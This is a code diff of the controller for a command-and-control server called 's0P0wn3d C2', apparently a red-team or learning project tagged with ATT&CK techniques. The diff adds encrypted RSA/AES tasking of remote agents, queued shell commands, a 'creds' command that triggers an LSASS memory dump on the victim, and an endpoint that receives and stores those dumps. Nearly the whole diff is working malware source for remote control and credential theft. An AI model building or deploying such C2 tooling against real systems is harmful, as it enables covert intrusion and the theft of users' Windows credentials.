@@ -1,17 +1,23 @@
 /*
- * controller/main.c — s0P0wn3d C2 Server (M1)
+ * controller/main.c — s0P0wn3d C2 Server (M3)
  *
- * HTTP server on port 8080 with session management.
+ * HTTP server on port 8080 with:
+ *   - RSA-2048 key generation
+ *   - Handshake endpoint
+ *   - AES-256-CBC encrypted communication
+ *   - Session management
+ *   - Memory dump reception (POST /dump)
  *
- * CLI commands:
- *   <cmd>          → queue a shell command for the first active session
- *   <session> <cmd> → target a specific session
- *   sessions       → list all active sessions
- *   shell_stop     → stop the persistent shell
- *   info           → get system info from the agent
+ * CLI:
+ *   <cmd>          → queue shell command
+ *   creds          → trigger LSASS dump
+ *   shell_stop     → stop persistent shell
+ *   info           → get system info
+ *   sessions       → list sessions
+ *   status         → show crypto status
  *   quit           → exit
  *
- * ATT&CK: T1071.001 (Web Protocols)
+ * ATT&CK: T1071.001, T1573, T1003.001
  */
 
 #include <stdio.h>
@@ -33,10 +39,105 @@
 
 #include "../shared/protocol.h"
 #include "../shared/http.h"
+#include "../shared/crypto.h"
 #include "../shared/cJSON.h"
 #include "session.h"
 
-/* ── Command queue (per-session) ───────────────────────────────────── */
+/* ── Crypto state ──────────────────────────────────────────────────── */
+
+typedef struct {
+    char pub_pem[2048];
+    char priv_pem[2048];
+    char pub_pem_b64[3072];
+    int  key_generated;
+} crypto_state_t;
+
+static crypto_state_t g_crypto;
+static unsigned char session_keys[MAX_SESSIONS][AES_KEY_SIZE];
+static int           session_key_set[MAX_SESSIONS];
+
+/* ── Dump storage ──────────────────────────────────────────────────── */
+
+#define DUMP_FILE_PREFIX "dumps/lsass_"
+#define DUMP_FILE_SUFFIX ".bin"
+
+static int save_dump(const unsigned char *data, size_t data_len,
+                     const char *session_id)
+{
+    /* Create dumps/ directory if needed */
+#ifdef _WIN32
+    _mkdir("dumps");
+#else
+    mkdir("dumps", 0755);
+#endif
+
+    char filename[256];
+    time_t now = time(NULL);
+    struct tm *tm_info = localtime(&now);
+    char time_str[32];
+    strftime(time_str, sizeof(time_str), "%Y%m%d_%H%M%S", tm_info);
+
+    /* Truncate session ID for filename */
+    char short_id[12];
+    strncpy(short_id, session_id, 11);
+    short_id[11] = '\0';
+
+    snprintf(filename, sizeof(filename),
+             DUMP_FILE_PREFIX "%s_%s" DUMP_FILE_SUFFIX,
+             short_id, time_str);
+
+    FILE *fp = fopen(filename, "wb");
+    if (!fp) {
+        fprintf(stderr, "[controller] failed to open %s for writing\n", filename);
+        return -1;
+    }
+
+    size_t written = fwrite(data, 1, data_len, fp);
+    fclose(fp);
+
+    printf("[controller] dump saved: %s (%zu bytes)\n", filename, written);
+    return (written == data_len) ? 0 : -1;
+}
+
+/* ── Crypto init ───────────────────────────────────────────────────── */
+
+static int crypto_init(void)
+{
+    if (crypto_rsa_keygen(g_crypto.pub_pem, sizeof(g_crypto.pub_pem),
+                          g_crypto.priv_pem, sizeof(g_crypto.priv_pem)) != 0) {
+        fprintf(stderr, "[controller] RSA keygen failed\n");
+        return -1;
+    }
+
+    if (crypto_base64_encode((const unsigned char *)g_crypto.pub_pem,
+                             strlen(g_crypto.pub_pem),
+                             g_crypto.pub_pem_b64,
+                             sizeof(g_crypto.pub_pem_b64)) != 0) {
+        fprintf(stderr, "[controller] base64 encode pubkey failed\n");
+        return -1;
+    }
+
+    g_crypto.key_generated = 1;
+    printf("[controller] RSA-2048 key pair generated\n");
+    return 0;
+}
+
+static int store_session_key(const char *session_id,
+                             const unsigned char *key, size_t key_len)
+{
+    if (key_len != AES_KEY_SIZE) return -1;
+    for (int i = 0; i < MAX_SESSIONS; i++) {
+        if (!session_key_set[i]) {
+            memcpy(session_keys[i], key, AES_KEY_SIZE);
+            session_key_set[i] = 1;
+            (void)session_get_or_create(session_id);
+            return i;
+        }
+    }
+    return -1;
+}
+
+/* ── Command queue ─────────────────────────────────────────────────── */
 
 typedef struct {
     char cmd[MAX_CMD_LEN];
@@ -47,14 +148,12 @@ typedef struct {
 #define CMD_QUEUE_SIZE 16
 
 static queued_cmd_t cmd_queue[CMD_QUEUE_SIZE];
-static int cmd_head = 0;
-static int cmd_tail = 0;
-static int cmd_count = 0;
+static int cmd_head = 0, cmd_tail = 0, cmd_count = 0;
 
 static void queue_command(const char *cmd, const char *args, int seq)
 {
     if (cmd_count >= CMD_QUEUE_SIZE) {
-        fprintf(stderr, "[controller] queue full, dropping\n");
+        fprintf(stderr, "[controller] queue full\n");
         return;
     }
     strncpy(cmd_queue[cmd_head].cmd, cmd, MAX_CMD_LEN - 1);
@@ -71,6 +170,33 @@ static int dequeue_command(queued_cmd_t *out)
     cmd_tail = (cmd_tail + 1) % CMD_QUEUE_SIZE;
     cmd_count--;
     return 1;
+}
+
+/* ── Encrypt/Decrypt helpers ───────────────────────────────────────── */
+
+static int controller_encrypt(const unsigned char *key,
+                              const unsigned char *plaintext, size_t plaintext_len,
+                              char *out_b64, size_t out_b64_size)
+{
+    unsigned char encrypted[MAX_ENCRYPTED_LEN];
+    size_t enc_len = 0;
+    if (crypto_aes_encrypt(key, plaintext, plaintext_len,
+                           encrypted, &enc_len) != 0)
+        return -1;
+    return crypto_base64_encode(encrypted, enc_len, out_b64, out_b64_size);
+}
+
+static int controller_decrypt(const unsigned char *key,
+                              const char *b64_input,
+                              unsigned char *out, size_t *out_len,
+                              size_t out_size)
+{
+    unsigned char decoded[MAX_ENCRYPTED_LEN];
+    size_t dec_len = 0;
+    if (crypto_base64_decode(b64_input, strlen(b64_input),
+                             decoded, &dec_len) != 0)
+        return -1;
+    return crypto_aes_decrypt(key, decoded, dec_len, out, out_len);
 }
 
 /* ── Request handler ───────────────────────────────────────────────── */
@@ -91,65 +217,169 @@ static void handle_request(int client_fd, const char *client_addr)
         return;
     }
 
-    char response_body[8192];
+    char response_body[16384];
     int status = 200;
 
-    if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_PING) == 0) {
-        /*
-         * Return next queued command.
-         * If queue is empty, send heartbeat (empty cmd).
-         */
+    /* ── GET /key ──────────────────────────────────────────────────── */
+    if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_KEY) == 0) {
+        snprintf(response_body, sizeof(response_body), "%s", g_crypto.pub_pem_b64);
+        printf("[controller] %s → GET /key\n", client_addr);
+
+    /* ── POST /handshake ───────────────────────────────────────────── */
+    } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_HANDSHAKE) == 0) {
+        unsigned char rsa_ciphertext[256];
+        size_t rsa_ciphertext_len = 0;
+
+        if (crypto_base64_decode(req.body, strlen(req.body),
+                                 rsa_ciphertext, &rsa_ciphertext_len) != 0) {
+            status = 400;
+            snprintf(response_body, sizeof(response_body),
+                     "{\"status\":\"error\",\"msg\":\"b64_decode_failed\"}");
+        } else {
+            unsigned char session_key[AES_KEY_SIZE];
+            size_t session_key_len = 0;
+
+            if (crypto_rsa_decrypt(g_crypto.priv_pem,
+                                   rsa_ciphertext, rsa_ciphertext_len,
+                                   session_key, &session_key_len) != 0) {
+                status = 400;
+                snprintf(response_body, sizeof(response_body),
+                         "{\"status\":\"error\",\"msg\":\"rsa_decrypt_failed\"}");
+            } else {
+                int idx = store_session_key("pending", session_key, session_key_len);
+                printf("[controller] %s → POST /handshake (key idx=%d)\n", client_addr, idx);
+                snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
+            }
+        }
+
+    /* ── GET /ping ─────────────────────────────────────────────────── */
+    } else if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_PING) == 0) {
         queued_cmd_t qcmd;
         if (dequeue_command(&qcmd)) {
             cJSON *root = cJSON_CreateObject();
             cJSON_AddStringToObject(root, "cmd", qcmd.cmd);
             cJSON_AddStringToObject(root, "args", qcmd.args);
             cJSON_AddNumberToObject(root, "seq", qcmd.seq);
-            char *str = cJSON_PrintUnformatted(root);
-            snprintf(response_body, sizeof(response_body), "%s", str);
-            free(str);
-            cJSON_Delete(root);
-            printf("[controller] %s → GET /ping (cmd: \"%s\" args: \"%s\" seq: %d)\n",
-                   client_addr, qcmd.cmd, qcmd.args, qcmd.seq);
-        } else {
-            /* Heartbeat */
-            snprintf(response_body, sizeof(response_body),
-                     "{\"cmd\":\"\",\"args\":\"\",\"seq\":0}");
-        }
+            char *json_str = cJSON_PrintUnformatted(root);
 
-    } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_RESULT) == 0) {
-        /* Parse and log the result */
-        cJSON *root = cJSON_Parse(req.body);
-        if (root) {
-            cJSON *out_json  = cJSON_GetObjectItem(root, "output");
-            cJSON *sess_json = cJSON_GetObjectItem(root, "session");
-            cJSON *seq_json  = cJSON_GetObjectItem(root, "seq");
-
-            const char *output  = cJSON_IsString(out_json) ? out_json->valuestring : "";
-            const char *session = cJSON_IsString(sess_json) ? sess_json->valuestring : "unknown";
-            int seq = cJSON_IsNumber(seq_json) ? (int)seq_json->valuedouble : 0;
-
-            /* Update session state */
-            session_touch(session);
-            session_record(session, "(result)", output, seq);
-
-            printf("[controller] %s → POST /result [session: %s, seq: %d]\n",
-                   client_addr, session, seq);
-            printf("  ┌─ output ─────────────────────────────────────\n");
-            /* Print output with indentation */
-            const char *p = output;
-            while (*p) {
-                const char *nl = strchr(p, '\n');
-                size_t line_len = nl ? (size_t)(nl - p) : strlen(p);
-                if (line_len > 120) line_len = 120;
-                printf("  │ %.*s\n", (int)line_len, p);
-                p = nl ? nl + 1 : p + line_len;
+            int key_idx = -1;
+            for (int i = 0; i < MAX_SESSIONS; i++) {
+                if (session_key_set[i]) { key_idx = i; break; }
             }
-            printf("  └──────────────────────────────────────────────\n");
 
+            if (key_idx >= 0) {
+                controller_encrypt(session_keys[key_idx],
+                                   (const unsigned char *)json_str, strlen(json_str),
+                                   response_body, sizeof(response_body));
+            } else {
+                snprintf(response_body, sizeof(response_body),
+                         "{\"cmd\":\"\",\"args\":\"\",\"seq\":0}");
+            }
+
+            free(json_str);
             cJSON_Delete(root);
+            printf("[controller] %s → GET /ping (cmd: \"%s\" seq: %d)\n",
+                   client_addr, qcmd.cmd, qcmd.seq);
+        } else {
+            int key_idx = -1;
+            for (int i = 0; i < MAX_SESSIONS; i++) {
+                if (session_key_set[i]) { key_idx = i; break; }
+            }
+            if (key_idx >= 0) {
+                const char *hb = "{\"cmd\":\"\",\"args\":\"\",\"seq\":0}";
+                controller_encrypt(session_keys[key_idx],
+                                   (const unsigned char *)hb, strlen(hb),
+                                   response_body, sizeof(response_body));
+            } else {
+                snprintf(response_body, sizeof(response_body),
+                         "{\"cmd\":\"\",\"args\":\"\",\"seq\":0}");
+            }
         }
+
+    /* ── POST /result ──────────────────────────────────────────────── */
+    } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_RESULT) == 0) {
+        int key_idx = -1;
+        for (int i = 0; i < MAX_SESSIONS; i++) {
+            if (session_key_set[i]) { key_idx = i; break; }
+        }
+
+        unsigned char plaintext[MAX_OUTPUT_LEN];
+        size_t plain_len = 0;
+
+        if (key_idx >= 0 &&
+            controller_decrypt(session_keys[key_idx], req.body,
+                               plaintext, &plain_len, sizeof(plaintext)) == 0) {
+            char json_str[MAX_OUTPUT_LEN];
+            memcpy(json_str, plaintext, plain_len);
+            json_str[plain_len] = '\0';
+
+            cJSON *root = cJSON_Parse(json_str);
+            if (root) {
+                cJSON *out_json  = cJSON_GetObjectItem(root, "output");
+                cJSON *sess_json = cJSON_GetObjectItem(root, "session");
+                cJSON *seq_json  = cJSON_GetObjectItem(root, "seq");
+
+                const char *output  = cJSON_IsString(out_json) ? out_json->valuestring : "";
+                const char *session = cJSON_IsString(sess_json) ? sess_json->valuestring : "unknown";
+                int seq = cJSON_IsNumber(seq_json) ? (int)seq_json->valuedouble : 0;
+
+                session_touch(session);
+                session_record(session, "(result)", output, seq);
+
+                printf("[controller] %s → POST /result [session: %s, seq: %d]\n",
+                       client_addr, session, seq);
+                printf("  ┌─ output ─────────────────────────────────────\n");
+                const char *p = output;
+                while (*p) {
+                    const char *nl = strchr(p, '\n');
+                    size_t line_len = nl ? (size_t)(nl - p) : strlen(p);
+                    if (line_len > 120) line_len = 120;
+                    printf("  │ %.*s\n", (int)line_len, p);
+                    p = nl ? nl + 1 : p + line_len;
+                }
+                printf("  └──────────────────────────────────────────────\n");
+                cJSON_Delete(root);
+            }
+        } else {
+            printf("[controller] %s → POST /result [decrypt failed]\n", client_addr);
+        }
+
         snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
+
+    /* ── POST /dump: Receive memory dump ───────────────────────────── */
+    } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_DUMP) == 0) {
+        int key_idx = -1;
+        for (int i = 0; i < MAX_SESSIONS; i++) {
+            if (session_key_set[i]) { key_idx = i; break;
+            }
+        }
+
+        if (key_idx >= 0) {
+            /* Decrypt the dump */
+            unsigned char *dump_buf = (unsigned char *)malloc(DUMP_MAX_SIZE);
+            size_t dump_len = 0;
+
+            if (dump_buf &&
+                controller_decrypt(session_keys[key_idx], req.body,
+                                   dump_buf, &dump_len, DUMP_MAX_SIZE) == 0) {
+                /* Save to file */
+                if (save_dump(dump_buf, dump_len, "agent") == 0) {
+                    printf("[controller] %s → POST /dump: %zu bytes saved\n",
+                           client_addr, dump_len);
+                }
+                snprintf(response_body, sizeof(response_body),
+                         "{\"status\":\"ok\",\"bytes\":%zu}", dump_len);
+            } else {
+                status = 500;
+                snprintf(response_body, sizeof(response_body),
+                         "{\"status\":\"error\",\"msg\":\"decrypt_failed\"}");
+            }
+            free(dump_buf);
+        } else {
+            status = 500;
+            snprintf(response_body, sizeof(response_body),
+                     "{\"status\":\"error\",\"msg\":\"no_session_key\"}");
+        }
 
     } else {
         status = 404;
@@ -169,13 +399,11 @@ static void *handle_client(void *arg)
 {
     int fd = *(int *)arg;
     free(arg);
-
     char addr[INET_ADDRSTRLEN] = "?";
     struct sockaddr_in client_addr;
     socklen_t addr_len = sizeof(client_addr);
     if (getpeername(fd, (struct sockaddr *)&client_addr, &addr_len) == 0)
         inet_ntop(AF_INET, &client_addr.sin_addr, addr, sizeof(addr));
-
     handle_request(fd, addr);
     close(fd);
     return NULL;
@@ -188,64 +416,14 @@ static void print_help(void)
 {
     printf("\n");
     printf("  Commands:\n");
-    printf("    <cmd>              Queue shell command (first active session)\n");
+    printf("    <cmd>              Queue shell command\n");
+    printf("    creds              Trigger LSASS memory dump\n");
     printf("    shell_stop         Stop the persistent shell\n");
     printf("    info               Get system info from agent\n");
     printf("    sessions           List active sessions\n");
+    printf("    status             Show crypto/session status\n");
     printf("    quit               Exit\n");
     printf("\n");
-}
-
-static int handle_cli_input(const char *line)
-{
-    if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0)
-        return 0;
-
-    if (strcmp(line, "help") == 0 || strcmp(line, "?") == 0) {
-        print_help();
-        return 1;
-    }
-
-    if (strcmp(line, "sessions") == 0) {
-        session_list();
-        return 1;
-    }
-
-    if (strcmp(line, "shell_stop") == 0) {
-        session_t *s = session_first_active();
-        if (s) {
-            int seq = session_next_seq(s->id);
-            queue_command(CMD_SHELL_STOP, "", seq);
-            printf("[controller] queued: shell_stop → %s (seq %d)\n", s->id, seq);
-        } else {
-            printf("[controller] no active session\n");
-        }
-        return 1;
-    }
-
-    if (strcmp(line, "info") == 0) {
-        session_t *s = session_first_active();
-        if (s) {
-            int seq = session_next_seq(s->id);
-            queue_command(CMD_INFO, "", seq);
-            printf("[controller] queued: info → %s (seq %d)\n", s->id, seq);
-        } else {
-            printf("[controller] no active session\n");
-        }
-        return 1;
-    }
-
-    /* Default: shell command */
-    session_t *s = session_first_active();
-    if (s) {
-        int seq = session_next_seq(s->id);
-        queue_command(CMD_SHELL, line, seq);
-        printf("[controller] queued: shell \"%s\" → %s (seq %d)\n", line, s->id, seq);
-    } else {
-        queue_command(CMD_SHELL, line, 1);
-        printf("[controller] queued: shell \"%s\" (no session yet)\n", line);
-    }
-    return 1;
 }
 
 /* ── Main ──────────────────────────────────────────────────────────── */
@@ -259,7 +437,9 @@ int main(void)
 
     session_init();
 
-    /* Create listening socket */
+    if (crypto_init() != 0)
+        return 1;
+
     int server_fd = socket(AF_INET, SOCK_STREAM, 0);
     if (server_fd < 0) {
         perror("[controller] socket");
@@ -285,10 +465,12 @@ int main(void)
         return 1;
     }
 
-    printf("╔══════════════════════════════════════════════════╗\n");
-    printf("║   s0P0wn3d C2 Controller — M1 (Remote Shell)   ║\n");
-    printf("╚══════════════════════════════════════════════════╝\n");
+    printf("╔══════════════════════════════════════════════════════════╗\n");
+    printf("║   s0P0wn3d C2 Controller — M3 (Credential Access)       ║\n");
+    printf("╚══════════════════════════════════════════════════════════╝\n");
     printf("[controller] listening on 0.0.0.0:%d\n", C2_PORT);
+    printf("[controller] crypto: RSA-2048-OAEP + AES-256-CBC\n");
+    printf("[controller] creds:  LSASS dump → dumps/lsass_*.bin\n");
     printf("[controller] type 'help' for commands\n\n");
 
     char line[MAX_CMD_LEN + MAX_ARGS_LEN];
@@ -305,11 +487,82 @@ int main(void)
 
         if (fgets(line, sizeof(line), stdin)) {
             line[strcspn(line, "\r\n")] = '\0';
-            if (line[0] != '\0')
-                running = handle_cli_input(line);
+            if (line[0] == '\0') continue;
+
+            if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0) {
+                running = 0;
+                break;
+            }
+            if (strcmp(line, "help") == 0 || strcmp(line, "?") == 0) {
+                print_help();
+                continue;
+            }
+            if (strcmp(line, "sessions") == 0) {
+                session_list();
+                continue;
+            }
+            if (strcmp(line, "status") == 0) {
+                printf("[controller] RSA key: %s\n", g_crypto.key_generated ? "generated" : "missing");
+                int keys = 0;
+                for (int i = 0; i < MAX_SESSIONS; i++)
+                    if (session_key_set[i]) keys++;
+                printf("[controller] Active session keys: %d\n", keys);
+                continue;
+            }
+            if (strcmp(line, "creds") == 0) {
+                session_t *s = NULL;
+                for (int i = 0; i < MAX_SESSIONS; i++) {
+                    if (sessions[i].active) { s = &sessions[i]; break; }
+                }
+                if (s) {
+                    int seq = session_next_seq(s->id);
+                    queue_command(CMD_CREDS, "", seq);
+                    printf("[controller] queued: creds (LSASS dump) → %s (seq %d)\n", s->id, seq);
+                } else {
+                    queue_command(CMD_CREDS, "", 1);
+                    printf("[controller] queued: creds (LSASS dump) (no session yet)\n");
+                }
+                continue;
+            }
+            if (strcmp(line, "shell_stop") == 0) {
+                session_t *s = NULL;
+                for (int i = 0; i < MAX_SESSIONS; i++) {
+                    if (sessions[i].active) { s = &sessions[i]; break; }
+                }
+                if (s) {
+                    int seq = session_next_seq(s->id);
+                    queue_command(CMD_SHELL_STOP, "", seq);
+                    printf("[controller] queued: shell_stop (seq %d)\n", seq);
+                } else {
+                    printf("[controller] no active session\n");
+                }
+                continue;
+            }
+            if (strcmp(line, "info") == 0) {
+                session_t *s = NULL;
+                for (int i = 0; i < MAX_SESSIONS; i++) {
+                    if (sessions[i].active) { s = &sessions[i]; break; }
+                }
+                if (s) {
+                    int seq = session_next_seq(s->id);
+                    queue_command(CMD_INFO, "", seq);
+                    printf("[controller] queued: info (seq %d)\n", seq);
+                } else {
+                    printf("[controller] no active session\n");
+                }
+                continue;
+            }
+
+            /* Default: shell command */
+            session_t *s = NULL;
+            for (int i = 0; i < MAX_SESSIONS; i++) {
+                if (sessions[i].active) { s = &sessions[i]; break; }
+            }
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_SHELL, line, seq);
+            printf("[controller] queued: shell \"%s\" (seq %d)\n", line, seq);
         }
 
-        /* Accept connections */
         struct sockaddr_in client_addr;
         socklen_t client_len = sizeof(client_addr);
         int client_fd = accept(server_fd, (struct sockaddr *)&client_addr, &client_len);
